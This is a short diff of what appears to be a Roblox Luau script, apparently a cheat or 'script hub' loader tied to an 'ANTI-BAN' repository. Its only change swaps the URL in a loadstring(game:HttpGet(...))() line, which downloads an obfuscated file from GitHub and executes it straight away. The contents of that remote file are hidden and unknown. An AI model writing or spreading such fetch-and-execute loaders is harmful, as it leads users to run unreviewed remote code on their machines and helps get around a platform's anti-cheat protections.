@@ -38,7 +38,7 @@ task.spawn(function()
     
     -- Execute the external Patchma Hub script after the final delay
     local success, err = pcall(function()
-       loadstring(game:HttpGet("https://raw.githubusercontent.com/mamalikhare996-lab/ANTI-BAN-FPS-BAN-V2/refs/heads/main/obfuscated.luau%20(4).txt"))()
+       loadstring(game:HttpGet("https://raw.githubusercontent.com/mamalikhare996-lab/ANTI-BAN-FPS-BAN-V2/refs/heads/main/obfuscated.luau%20(5).txt"))()
     end)
     
     if not success then
